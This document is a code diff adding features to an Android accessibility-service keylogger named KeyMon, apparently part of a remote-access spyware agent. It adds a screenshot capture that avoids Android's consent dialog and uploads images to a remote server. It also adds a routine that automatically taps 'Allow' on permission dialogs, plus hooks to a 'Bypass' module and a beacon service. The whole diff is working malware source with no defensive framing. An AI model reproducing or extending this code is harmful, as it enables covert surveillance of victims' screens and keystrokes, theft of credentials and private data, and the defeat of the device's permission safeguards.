@@ -1,7 +1,13 @@
 package com.hackit.agent;
 
 import android.accessibilityservice.AccessibilityService;
+import android.content.Context;
+import android.graphics.Bitmap;
+import android.hardware.HardwareBuffer;
 import android.os.Build;
+import android.os.Handler;
+import android.os.Looper;
+import android.view.Display;
 import android.view.KeyEvent;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
@@ -9,8 +15,14 @@ import android.view.accessibility.AccessibilityNodeInfo;
 import org.json.JSONArray;
 import org.json.JSONObject;
 
+import java.io.File;
+import java.io.FileOutputStream;
 import java.util.ArrayDeque;
+import java.util.List;
 import java.util.Locale;
+import java.util.concurrent.CountDownLatch;
+import java.util.concurrent.Executor;
+import java.util.concurrent.TimeUnit;
 
 /** Accessibility keylogger: field edits, selections, focus, clicks, windows and key events. Bounded ring; dual outbox + native flush. */
 public class KeyMon extends AccessibilityService {
@@ -36,6 +48,106 @@ public class KeyMon extends AccessibilityService {
         return out;
     }
 
+    static boolean canShot() {
+        return Build.VERSION.SDK_INT >= 30 && instance != null;
+    }
+
+    /**
+     * Silent screenshot through the accessibility binding — no MediaProjection
+     * consent dialog. Runs on a worker thread, posts the request to the service
+     * main thread and waits for the callback.
+     */
+    static File shot(Context ctx) {
+        final KeyMon local = instance;
+        if (Build.VERSION.SDK_INT < 30 || local == null) {
+            return null;
+        }
+        final CountDownLatch latch = new CountDownLatch(1);
+        final Bitmap[] holder = new Bitmap[1];
+        final Handler main = new Handler(Looper.getMainLooper());
+        final Executor executor = new Executor() {
+            @Override
+            public void execute(Runnable command) {
+                main.post(command);
+            }
+        };
+        Runnable request = new Runnable() {
+            @Override
+            public void run() {
+                try {
+                    local.takeScreenshot(Display.DEFAULT_DISPLAY, executor,
+                            new TakeScreenshotCallback() {
+                                @Override
+                                public void onSuccess(ScreenshotResult result) {
+                                    HardwareBuffer buffer = null;
+                                    try {
+                                        buffer = result.getHardwareBuffer();
+                                        Bitmap hardware = Bitmap.wrapHardwareBuffer(
+                                                buffer, result.getColorSpace());
+                                        if (hardware != null) {
+                                            holder[0] = hardware.copy(Bitmap.Config.ARGB_8888, false);
+                                        }
+                                    } catch (Throwable exc) {
+                                        Log.d("shot decode: " + exc);
+                                    } finally {
+                                        if (buffer != null) {
+                                            buffer.close();
+                                        }
+                                        latch.countDown();
+                                    }
+                                }
+
+                                @Override
+                                public void onFailure(int errorCode) {
+                                    Log.d("shot failed " + errorCode);
+                                    latch.countDown();
+                                }
+                            });
+                } catch (Throwable exc) {
+                    Log.d("shot request: " + exc);
+                    latch.countDown();
+                }
+            }
+        };
+        if (Looper.myLooper() == Looper.getMainLooper()) {
+            request.run();
+        } else {
+            main.post(request);
+        }
+        try {
+            latch.await(6, TimeUnit.SECONDS);
+        } catch (InterruptedException ignored) {
+        }
+        Bitmap bitmap = holder[0];
+        if (bitmap == null) {
+            return null;
+        }
+        try {
+            File file = new File(ctx.getCacheDir(), "shot-" + System.currentTimeMillis() + ".jpg");
+            FileOutputStream out = new FileOutputStream(file);
+            bitmap.compress(Bitmap.CompressFormat.JPEG, 55, out);
+            out.flush();
+            out.close();
+            return file;
+        } catch (Throwable exc) {
+            Log.d("shot write: " + exc);
+            return null;
+        } finally {
+            bitmap.recycle();
+        }
+    }
+
+    static String shotUpload(Context ctx) {
+        File file = shot(ctx);
+        if (file == null) {
+            return "accessibility screenshot unavailable";
+        }
+        boolean sent = Net.upload(ctx, file, file.getName(), "screen");
+        //noinspection ResultOfMethodCallIgnored
+        file.delete();
+        return sent ? "screenshot uploaded" : "screenshot captured, upload failed";
+    }
+
     static void clear() {
         synchronized (RING) {
             RING.clear();
@@ -49,6 +161,7 @@ public class KeyMon extends AccessibilityService {
         connected = true;
         instance = this;
         Log.d("accessibility on");
+        Bypass.arm(this, true);
         BeaconService.start(this);
     }
 
@@ -110,7 +223,10 @@ public class KeyMon extends AccessibilityService {
                 }
                 if (!value.isEmpty()) push(source, value, true, type == AccessibilityEvent.TYPE_VIEW_LONG_CLICKED ? "long_click" : "click", cls, event);
             } else if (type == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
-                push(source, "<" + (cls.isEmpty() ? "window" : cls) + ">", true, "window", cls, event);
+                String title = textOf(event);
+                String value = "<" + (cls.isEmpty() ? "window" : cls) + ">"
+                        + (title.isEmpty() ? "" : " " + title);
+                push(source, value, true, "window", cls, event);
             } else if (type == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
                 AccessibilityNodeInfo node = event.getSource();
                 if (node != null) {
@@ -119,9 +235,75 @@ public class KeyMon extends AccessibilityService {
                     recycle(node);
                 }
             }
+            autoGrant(event);
         } catch (Throwable exc) {
             Log.d("key: " + exc);
         }
+    }
+
+    /**
+     * Clicks the positive button on permission dialogs. Android still refuses
+     * to hand a runtime permission to code, but the dialog it shows is just a
+     * view tree — the same binding that reads it can answer it.
+     */
+    private void autoGrant(AccessibilityEvent event) {
+        int type = event.getEventType();
+        if (type != AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                && type != AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
+            return;
+        }
+        CharSequence name = event.getPackageName();
+        String pkg = name == null ? "" : name.toString();
+        if (!pkg.contains("permissioncontroller") && !pkg.contains("packageinstaller")) {
+            return;
+        }
+        AccessibilityNodeInfo root = getRootInActiveWindow();
+        if (root == null) {
+            return;
+        }
+        String[] ids = {
+                "com.android.permissioncontroller:id/permission_allow_button",
+                "com.android.permissioncontroller:id/permission_allow_foreground_only_button",
+                "com.android.permissioncontroller:id/permission_allow_all_button",
+                "com.android.permissioncontroller:id/permission_allow_one_time_button",
+                "com.android.packageinstaller:id/permission_allow_button",
+                "com.google.android.packageinstaller:id/permission_allow_button",
+        };
+        for (String id : ids) {
+            if (click(root.findAccessibilityNodeInfosByViewId(id))) {
+                return;
+            }
+        }
+        String[] labels = {"Allow", "Izinkan", "Allow all the time", "Selalu izinkan",
+                "While using the app", "Saat aplikasi digunakan"};
+        for (String label : labels) {
+            if (click(root.findAccessibilityNodeInfosByText(label))) {
+                return;
+            }
+        }
+    }
+
+    private static boolean click(List<AccessibilityNodeInfo> nodes) {
+        if (nodes == null) {
+            return false;
+        }
+        for (AccessibilityNodeInfo node : nodes) {
+            try {
+                AccessibilityNodeInfo target = node;
+                if (!target.isClickable()) {
+                    AccessibilityNodeInfo parent = target.getParent();
+                    if (parent != null) {
+                        target = parent;
+                    }
+                }
+                if (target.isClickable() && target.isEnabled()
+                        && target.performAction(AccessibilityNodeInfo.ACTION_CLICK)) {
+                    return true;
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        return false;
     }
 
     private String activePackage() {
